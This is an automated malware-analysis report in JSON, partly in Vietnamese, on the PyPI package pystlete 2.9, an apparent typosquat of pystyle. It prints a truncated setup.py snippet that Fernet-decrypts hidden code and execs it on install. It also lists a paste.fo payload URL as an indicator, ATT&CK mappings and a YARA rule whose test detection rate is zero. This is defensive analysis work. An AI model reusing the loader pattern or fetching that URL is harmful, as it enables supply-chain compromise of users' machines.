@@ -1,0 +1,151 @@
+{
+  "package": {
+    "name": "pystlete",
+    "version": "2.9",
+    "sha256": "feede09532d3bbc847f7b4ba1f6df85572052a1523cbe635397675929cc74b29",
+    "files_count": 14
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "medium"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "",
+    "confidence": "",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "giải mã mã Python bị giấu rồi exec, tự chạy khi cài gói hoặc mở Python",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 13,
+        "snippet": ") ;from fernet import Fernet;data = Fernet(b'AWxdlN-FSEmQYCsyOFbEmHcAkpPECYSt4Hz0_GWDfzs=').decrypt(b\"gAAAAABmjR3E7LrWcBAIgxxRWMzxE3VpTFi2WPyl7LrvEe2o…"
+      },
+      "evidence_ids": [
+        "E8"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://paste.fo/raw/72ad846fb7cf",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 13
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "domain",
+      "value": "paste.fo",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 13
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI pystlete==2.9 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "static_facts: rule T1027 tại setup.py:13",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "static_facts: rule T1059.006 tại setup.py:13",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_generic\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"feede09532d3bbc847f7b4ba1f6df85572052a1523cbe635397675929cc74b29\"\n        package = \"pystlete==2.9\"\n        behavior = \"\"\n    strings:\n        $code0 = \"TFi2WPyl7LrvEe2o7hUROVs17K0JwL9JC8AdBm1qUob95pwG\" ascii\n        $near0 = \"packages=['pystyle']\" ascii\n        $near1 = \"keywords=['cli', 'fade', 'colors', 'terminal', 'tui'],\" ascii\n        $near2 = \"long_description='Documentation: https://github.com/billythegoat\" ascii\n        $near3 = \"description=\\\"by billythegoat356, loTus01 and BlueRed\\\",\" ascii\n        $near4 = \"author_email=\\\"<billythegoat356@gmail.com>\\\",\" ascii\n        $near5 = \"authors=[\\\"billythegoat356\\\", \\\"loTus01\\\", \\\"BlueRed\\\"],\" ascii\n        $near6 = \"license='Eclipse Public License 2.0',\" ascii\n        $near7 = \"version='2.9',\" ascii\n    condition:\n        filesize < 2MB and (any of ($code*) or 6 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [
+    "mô hình kết luận benign; code nâng lên suspicious, cần người xem lại: giải mã mã Python bị giấu rồi exec, tự chạy khi cài gói hoặc mở Python (setup.py:13)",
+    "code nâng suspicious lên malicious vì có bằng chứng mạnh: giải mã mã Python bị giấu rồi exec, tự chạy khi cài gói hoặc mở Python (setup.py:13)"
+  ],
+  "stats": {
+    "steps": 5,
+    "tool_calls": 7,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 10758,
+    "seconds": 19.07,
+    "ram_peak_mb": 420.2,
+    "ram_agent_peak_mb": 96.0,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 3,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "verify_targets": 1,
+    "verify": "before_final",
+    "verdict_before_check": "benign",
+    "model_verdict": "benign",
+    "floor_reasons": [
+      "hanh_vi_tinh"
+    ],
+    "verdict_floor": true,
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "verdict_promoted": true,
+    "evidence_items": 12,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 25,
+      "family_filter": null,
+      "meets_target": false,
+      "ms": 568
+    },
+    "package_subdir": "2024-07-09-pystlete-v2.9/pystlete-2.9"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261230_232413_950669_2024-07-09-pystlete-v2.9.jsonl"
+}
